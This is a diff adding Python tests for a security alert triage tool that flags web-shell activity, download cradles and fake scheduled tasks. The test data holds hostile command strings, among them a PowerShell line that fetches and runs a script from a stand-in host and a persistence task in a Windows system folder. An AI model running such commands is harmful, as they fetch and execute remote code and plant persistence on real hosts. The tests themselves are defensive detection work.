@@ -59,3 +59,91 @@ def test_guardrail_blocks_close_but_keeps_true_positive():
     out, _ = apply_guardrails(_verdict(), {"ALERT"}, injection_markers=[], playbook={},
                               budget_exhausted=False, strong_signs=[])
     assert out["verdict"] == "Benign Positive"
+
+
+# --- critical signs: a web or database server used as a web shell ----------------------------------------
+WEB_SHELL = [
+    r'"C:\Windows\System32\cmd.exe" /c hostname > C:\Windows\TEMP\o_k2m9qa.txt 2>&1',
+    r'"C:\Windows\System32\cmd.exe" /c set /a 1234+5678 > C:\Windows\TEMP\o_x7p3zd.txt 2>&1',
+    r'"cmd" /c (echo QZ19d4b7e2a0 & hostname & whoami) > %TEMP%\o 2> %TEMP%\e',
+    r'cmd.exe /c echo MK5a0c7e91 && powershell -NoP -NonI -W Hidden -EncodedCommand JABhAD0AMQA7AA==',
+    r'powershell -nop -ep bypass -w hid -c "iex((iwr -UseBasicParsing https://relay.example/nc.ps1).Content)"',
+    r'whoami',
+    r'cmd /c net localgroup administrators',
+]
+# Real business software that starts PowerShell from Tomcat (an ERP server): must stay a strong sign only.
+ERP = [
+    r'powershell -NoLogo -NoProfile -NonInteractive -Command "(Get-SmbShare -Name ERP_DATA).Path"',
+    "powershell -EncodedCommand WwBTAHkAcwB0AGUAbQAuAFMAZQBjAHUAcgBpAHQAeQAuAFAAcgBpAG4AYwBpAHAAYQBsAC4AVwBpAG4AZABvAHcAcwBJAGQAZQBuAHQAaQB0AHkAXQA6ADoARwBlAHQAQwB1AHIAcgBlAG4AdAAoACkALgBOAGEAbQBlAA==",
+    r'reg query "HKEY_LOCAL_MACHINE\SOFTWARE\ExampleVendor\ERP" /v Hosting',
+]
+
+
+def _fields(cmd, parent="w3wp.exe"):
+    return f"process.command_line: {cmd}\nprocess.name: cmd.exe\nprocess.parent.name: {parent}\n"
+
+
+def test_web_shell_commands_are_critical():
+    for cmd in WEB_SHELL:
+        signs = strong_signs.critical_from_alert(_fields(cmd))
+        assert signs and "web shell" in signs[0], cmd
+        assert "relay.example" not in signs[0] and "QZ19" not in signs[0]     # no alert values in operator text
+    for cmd in ERP:
+        assert not strong_signs.critical_from_alert(_fields(cmd, "tomcat10.exe")), cmd
+        assert strong_signs.from_alert(_fields(cmd, "tomcat10.exe"))           # still a strong sign
+    # the same commands from a normal parent are not critical
+    assert not strong_signs.critical_from_alert(_fields("whoami", "explorer.exe"))
+
+
+def test_critical_when_the_server_is_further_up_the_tree():
+    text = _fields('powershell -NoProfile -Command "whoami"', "cmd.exe")
+    assert not strong_signs.critical_from_alert(text)
+    tree = {"ancestors_oldest_last": [{"process.name": "cmd.exe"}, {"process.name": "w3wp.exe"}]}
+    server = strong_signs.server_in_tree("get_process_tree", tree)
+    assert server == "w3wp.exe" and strong_signs.critical_from_alert(text, server)
+
+
+def test_download_cradle_and_suspicious_scheduled_tasks_are_strong_signs():
+    cradle = "process.command_line: powershell iex ((New-Object Net.WebClient).DownloadString('https://x.example/a'))"
+    assert any("downloads a script" in s for s in strong_signs.from_alert(cradle))
+    temp_task = r"process.command_line: schtasks /create /tn SvcHelper /tr C:\Windows\TEMP\helper.exe /sc onlogon /f"
+    assert any("temp or user folder" in s for s in strong_signs.from_alert(temp_task))
+    fake_windows = (r"process.command_line: schtasks.exe /create /tn \Microsoft\Windows\Maintenance\HealthTask "
+                    r'/tr "C:\Windows\System32\inetsrv\w3wp.exe" /sc minute /mo 1 /ru "SYSTEM"')
+    assert any("Windows system task folder" in s for s in strong_signs.from_alert(fake_windows))
+    vendor = (r'process.command_line: schtasks /create /tn "Launch Adobe CCXProcess" /tr '
+              r'"C:\Program Files\Adobe\Adobe Creative Cloud Experience\CCXProcess.exe" /sc daily /st 14:04 -f')
+    assert not strong_signs.from_alert(vendor)
+
+
+def test_critical_sign_makes_a_high_true_positive():
+    sign = ["the web/database server process w3wp.exe runs discovery commands: this is how a web shell is used"]
+    for verdict in ("Benign Positive", "Needs Human Review", "False Positive"):
+        out, notes = apply_guardrails(_verdict(verdict), {"ALERT"}, injection_markers=[], playbook={},
+                                      budget_exhausted=False, strong_signs=[], critical_signs=sign)
+        assert out["verdict"] == "True Positive" and out["severity"] == "High" and out["should_escalate"]
+        assert out["summary"].startswith("Automatic check:") and out["confidence"] >= 90
+        assert out["recommended_actions"][0]["priority"] == "immediate"
+        assert any("critical attack sign" in n for n in notes)
+
+
+def test_informational_only_for_closed_alerts():
+    v = _verdict("Needs Human Review")
+    v.severity = "Informational"
+    out, _ = apply_guardrails(v, {"ALERT"}, injection_markers=[], playbook={}, budget_exhausted=False,
+                              strong_signs=["started by w3wp.exe"])
+    assert out["severity"] == "Medium"
+    v = _verdict("Benign Positive")
+    v.severity = "Informational"
+    out, _ = apply_guardrails(v, {"ALERT"}, injection_markers=[], playbook={}, budget_exhausted=False)
+    assert out["severity"] == "Informational"
+
+
+def test_flood_and_suppressions_never_cover_a_critical_sign():
+    import flood
+    import suppress
+    ctx = {"rule": {"mitre": [{"tactic": "Persistence"}]}, "fields_text": _fields(WEB_SHELL[0])}
+    assert flood.blocked(ctx) and flood.blocked(ctx) != flood.HIGH_IMPACT
+    assert suppress.blocked(ctx)
+    ctx["fields_text"] = _fields(ERP[0], "tomcat8.exe")
+    assert flood.blocked(ctx) is None and suppress.blocked(ctx) is None
